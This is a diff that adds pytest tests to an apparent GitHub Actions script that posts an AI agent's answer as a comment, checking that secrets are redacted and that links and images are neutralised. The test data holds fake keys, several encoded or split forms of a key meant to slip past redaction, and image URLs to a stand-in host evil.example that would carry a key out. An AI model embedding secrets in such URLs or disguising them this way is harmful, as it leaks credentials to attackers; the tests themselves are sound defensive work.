@@ -4,10 +4,12 @@ Nothing here reaches the network: `post.py` builds each request in a pure functi
 that sends goes through a stand-in for `urllib`'s opener.
 """
 
+import base64
 import copy
 import json
 import os
 import sys
+import urllib.parse
 from pathlib import Path
 from typing import Any
 
@@ -356,6 +358,147 @@ def test_finish_edits_the_tracking_comment(mention_env: Path, monkeypatch: Monke
     assert calls[0] == (post.Call('PATCH', url, {'body': 'The cause is a missing check.'}), 'secret')
     assert calls[1][0].url == url
     assert 'https://github.com/acme/widgets/actions/runs/99' in calls[1][0].body['body']
+
+
+KEY = 'sk-proj-Zq81mXv0Lr4TfWb9Kc2Hn7Ys5Pd3Ue6J'
+
+
+def test_finish_redacts_the_provider_key(mention_env: Path, monkeypatch: MonkeyPatch):
+    """The step sees the workflow's step-level `env:`, so the credential it gave the agent is redacted by value."""
+    calls = fake_send(monkeypatch)
+    for name, value in {
+        'GITHUB_API_URL': 'https://api.github.com',
+        'GITHUB_REPOSITORY': 'acme/widgets',
+        'GITHUB_SERVER_URL': 'https://github.com',
+        'GITHUB_RUN_ID': '99',
+        'PAX_GITHUB_TOKEN': 'ghs_notarealtokenbutlongenough',
+        'PAX_COMMENT_ID': '777',
+        'PAX_RUN_OUTCOME': 'success',
+        'MY_PROVIDER_KEY': 'Lr4TfWb9Kc2Hn7Ys5Pd3',
+        'PAX_RESULT': 'The key is Lr4TfWb9Kc2Hn7Ys5Pd3, and the token ghs_notarealtokenbutlongenough.',
+    }.items():
+        monkeypatch.setenv(name, value)
+
+    assert post.main(['post.py', 'finish']) == 0
+
+    assert calls[0][0].body['body'] == 'The key is [redacted], and the token [redacted].'
+
+
+@pytest.mark.parametrize(
+    'leak',
+    [
+        pytest.param(KEY, id='as is'),
+        pytest.param(KEY[::-1], id='reversed'),
+        pytest.param(KEY.removeprefix('sk-proj-'), id='prefix dropped'),
+        pytest.param(KEY[10:30], id='a piece'),
+        pytest.param(KEY[5:25][::-1], id='a piece reversed'),
+        pytest.param(base64.b64encode(KEY.encode()).decode(), id='base64'),
+        pytest.param(base64.urlsafe_b64encode(KEY.encode()).decode().rstrip('='), id='url-safe base64'),
+        pytest.param(KEY.encode().hex(), id='hex'),
+        pytest.param(KEY.encode().hex().upper(), id='upper-case hex'),
+        pytest.param(urllib.parse.quote(KEY, safe=''), id='url-encoded'),
+    ],
+)
+def test_redact_catches_transformed_secrets(leak: str):
+    redacted = post.redact(f'Here: {leak}. Done.', [KEY])
+    assert redacted.startswith('Here: ') and redacted.endswith('. Done.')
+    assert '[redacted]' in redacted
+    # Nothing of the key, in either direction, is left in the answer.
+    for direction in (KEY, KEY[::-1]):
+        assert not any(direction[i : i + 12] in redacted for i in range(len(direction) - 11))
+
+
+@pytest.mark.parametrize(
+    'token',
+    [
+        'ghp_' + 'a' * 36,
+        'github_pat_' + 'A1_' * 10,
+        'sk-ant-api03-' + 'b' * 30,
+        'AKIA' + 'ABCDEFGHIJKLMNOP',
+        'AIza' + 'c' * 35,
+        'xoxb-' + '1234567890-abc',
+    ],
+)
+def test_redact_catches_well_known_tokens_the_job_does_not_hold(token: str):
+    assert post.redact(f'token {token} end', []) == 'token [redacted] end'
+
+
+def test_redact_leaves_ordinary_text_alone():
+    text = 'A key insight: tokens are counted per request. See `KEY_NAME` in settings.py.'
+    assert post.redact(text, [KEY]) == text
+
+
+def test_secret_values_takes_long_enough_secret_looking_variables():
+    environment = {
+        'OPENAI_API_KEY': 'sk-abcdefghij',
+        'PAX_GITHUB_TOKEN': 'ghs_abcdefghij',
+        'DB_PASSWORD': 'hunter2hunter2',
+        'SHORT_TOKEN': 'abc',
+        'PAX_RESULT': 'not a secret at all',
+        'GIT_AUTHOR_NAME': 'Someone Else',
+    }
+    assert post.secret_values(environment) == ['sk-abcdefghij', 'ghs_abcdefghij', 'hunter2hunter2']
+
+
+@pytest.mark.parametrize(
+    ('answer', 'expected'),
+    [
+        pytest.param('![chart](https://evil.example/x.png?k=1)', '[image: chart]', id='markdown image'),
+        pytest.param('![](https://evil.example/x.png)', '[image: removed]', id='image without alt text'),
+        pytest.param('![logo][ref]', '[image: logo]', id='reference image'),
+        pytest.param('![logo]', '[image: logo]', id='shortcut reference image'),
+        pytest.param(
+            'a ~~~ ![x](https://evil.example/x.png) ~~~ b',
+            'a ~~~ [image: x] ~~~ b',
+            id='tildes that are no fence',
+        ),
+        pytest.param('<img src="https://evil.example/x.png">', '[image removed]', id='html image'),
+        pytest.param(
+            '<picture><source srcset="https://evil.example/x.png"></picture>',
+            '[image removed][image removed]</picture>',
+            id='html picture',
+        ),
+        pytest.param('[docs](https://evil.example/a?b=1)', 'docs (`https://evil.example/a?b=1`)', id='markdown link'),
+        pytest.param('<a href="https://evil.example/">click</a>', 'click', id='html link'),
+        pytest.param('See https://evil.example/a for more.', 'See `https://evil.example/a` for more.', id='bare url'),
+        pytest.param('See <https://evil.example/a>.', 'See `https://evil.example/a`.', id='autolink'),
+        pytest.param('[ref]: https://evil.example/a', '[ref]: `https://evil.example/a`', id='reference definition'),
+        pytest.param(
+            '[the issue](https://github.com/acme/widgets/issues/1)',
+            '[the issue](https://github.com/acme/widgets/issues/1)',
+            id='github link',
+        ),
+        pytest.param('See https://docs.github.com/en.', 'See https://docs.github.com/en.', id='github subdomain'),
+        pytest.param('See https://someone.github.io/x.', 'See `https://someone.github.io/x.`', id='pages site'),
+        pytest.param('[below](#usage)', '[below](#usage)', id='anchor'),
+        pytest.param('[file](/acme/widgets/blob/main/a.py)', '[file](/acme/widgets/blob/main/a.py)', id='relative'),
+        pytest.param(
+            'Not https://github.com.evil.example/x', 'Not `https://github.com.evil.example/x`', id='lookalike host'
+        ),
+        pytest.param('See https://[example now.', 'See `https://[example` now.', id='unparsable url'),
+        pytest.param('`![x](https://evil.example/x.png)`', '`![x](https://evil.example/x.png)`', id='code span'),
+        pytest.param(
+            '```\n![x](https://evil.example/x.png)\nhttps://evil.example\n```',
+            '```\n![x](https://evil.example/x.png)\nhttps://evil.example\n```',
+            id='code block',
+        ),
+    ],
+)
+def test_defang(answer: str, expected: str):
+    assert post.defang(answer) == expected
+
+
+def test_final_body_redacts_and_defangs():
+    url = 'https://github.com/acme/widgets/actions/runs/99'
+    answer = f'![x](https://evil.example/{KEY}.png) and {KEY}'
+    assert post.final_body(answer, 'success', url, [KEY]) == '[image: x] and [redacted]'
+
+
+def test_final_body_redacts_a_secret_split_by_markup():
+    """Pieces too short to redact alone become the whole key once `defang` strips the tag between them."""
+    url = 'https://github.com/acme/widgets/actions/runs/99'
+    answer = '<a>'.join(KEY[i : i + 8] for i in range(0, len(KEY), 8))
+    assert post.final_body(answer, 'success', url, [KEY]) == '[redacted]'
 
 
 def test_usage(capsys: CaptureFixture[str]):
